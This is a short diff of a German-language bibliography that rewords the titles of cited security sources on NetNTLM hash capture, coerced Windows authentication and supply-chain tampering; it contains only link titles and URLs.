+- [12] [osandamalith.com – Interessante Orte zum Stehlen von NetNTLM-Hashes](https://osandamalith.com/2017/03/24/places-of-interest-in-stealing-netntlm-hashes)
 - [13] [soufianetahiri/TeamsNTLMLeak](https://github.com/soufianetahiri/TeamsNTLMLeak/blob/main/README.md)
 - [14] [p0dalirius/windows-coerced-authentication-methods](https://github.com/p0dalirius/windows-coerced-authentication-methods)
-- [15] [HTB: Hercules — ODT-NTLM-Erfassung durch externes Objekt](https://0xdf.gitlab.io/2026/09/21/htb-hercules.html)
-- [16] [Google Threat Intelligence Group und Mandiant – Untersuchung kurzlebiger Manipulationen der Lieferkette](https://cloud.google.com/blog/topics/threat-intelligence/investigating-ephemeral-supply-chain-tampering)
+- [15] [HTB: Hercules — NTLM-Erfassung durch ODT-externes Objekt](https://0xdf.gitlab.io/2026/09/21/htb-hercules.html)
+- [16] [Google Threat Intelligence Group und Mandiant – Untersuchung manipulierter, kurzlebiger Lieferketten](https://cloud.google.com/blog/topics/threat-intelligence/investigating-ephemeral-supply-chain-tampering)
